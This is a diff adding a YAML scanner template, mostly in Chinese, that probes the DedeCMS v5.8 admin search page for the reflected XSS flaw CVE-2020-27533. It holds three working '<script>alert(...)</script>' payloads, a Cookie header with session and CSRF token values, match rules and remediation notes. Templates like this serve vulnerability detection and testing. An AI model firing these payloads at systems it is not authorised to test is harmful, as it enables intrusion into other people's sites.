@@ -1,0 +1,75 @@
+Id:
+VulnIde: 'vuln-Tss-20953'
+Name: '织梦-CVE-2020-27533-DedeCMS-v.5.8搜索功能-_keyword_参数XSS漏洞-PoC（同结构参数变体合并 x3）'
+CVEId: 'CVE-2020-27533'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/DedeCMSv5-master/src/dede/action_search.php?q=$payload'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      Cookie: menuitems=1_1%2C2_1%2C3_1; PHPSESSID=dgj9gs48q9nbrckdq0ei5grjd7; _csrf_name_7ac3ea0e=8a824367d97bb8f984d4af7a1ad11308; _csrf_name_7ac3ea0e__ckMd5=c692dd4f707ea756; DedeUserID=1; DedeUserID__ckMd5=7e44b1ee92d784aa; DedeLoginTime=1603530632; DedeLoginTime__ckMd5=69967c5a8db15fb4; dede_csrf_token=80866e4429220e784f2514d38de9a5ea; dede_csrf_token__ckMd5=de396c60d5d75d93
+    Payloads:
+      - '"><script>alert(tss275332)</script>'
+      - '"><script>alert(tss275333)</script>'
+      - '"><script>alert(tss027533)</script>'
+    PayloadVar: payload
+    Remark: '同 URL 结构多参数变体合并（3 个 payload 枚举，命中即停）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      tss275332
+      tss275333
+      tss027533
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '6.1'
+CvssVector: ""
+AffectedProducts: '多参数变体合并模板（成员见合并报告）'
+Description: |-
+  【合并说明】本模板由 3 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /DedeCMSv5-master/src/dede/action_search.php，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+  【原始成员】
+  - vuln-cve-2020-27533-2.yaml | 织梦-CVE-2020-27533-DedeCMS-v.5.8搜索功能-_keyword_参数XSS
+  - vuln-cve-2020-27533-3.yaml | 织梦-CVE-2020-27533-DedeCMS-v.5.8搜索功能-_keyword_参数XSS
+  - vuln-cve-2020-27533.yaml | 织梦-CVE-2020-27533-DedeCMS-v.5.8搜索功能-_keyword_参数XSS
+  
+  【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+Solution: |-
+  对所有输出做 HTML 上下文编码；对富文本用白名单过滤；配置 CSP 降低 XSS 影响。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  https://nvd.nist.gov/vuln/detail/CVE-2020-27533 http://127.0.0.1
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 织梦-CVE-2020-27533-DedeCMS-v.5.8搜索功能-_keyword_参数XSS漏洞-PoC（同结构参数变体合并 x3）
+    Description: |
+      【合并说明】本模板由 3 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /DedeCMSv5-master/src/dede/action_search.php，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+      【原始成员】
+      - vuln-cve-2020-27533-2.yaml | 织梦-CVE-2020-27533-DedeCMS-v.5.8搜索功能-_keyword_参数XSS
+      - vuln-cve-2020-27533-3.yaml | 织梦-CVE-2020-27533-DedeCMS-v.5.8搜索功能-_keyword_参数XSS
+      - vuln-cve-2020-27533.yaml | 织梦-CVE-2020-27533-DedeCMS-v.5.8搜索功能-_keyword_参数XSS
+      
+      【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+      【判定依据】响应体命中 MatchRules 特征组合（见判定规则留痕）即判定存在漏洞。
+    Solution: |
+      对所有输出做 HTML 上下文编码；对富文本用白名单过滤；配置 CSP 降低 XSS 影响。
+    AffectedProducts: 多参数变体合并模板
+  en:
+    Name: Merged parameter-variant template (x3)
+    Description: |
+      Merged from 3 corpus templates sharing the same request structure with different parameter values; parameter differences are enumerated via Payloads ($payload), stop on hit.
+    Solution: |
+      Upgrade and harden the affected component.
+    AffectedProducts: ""
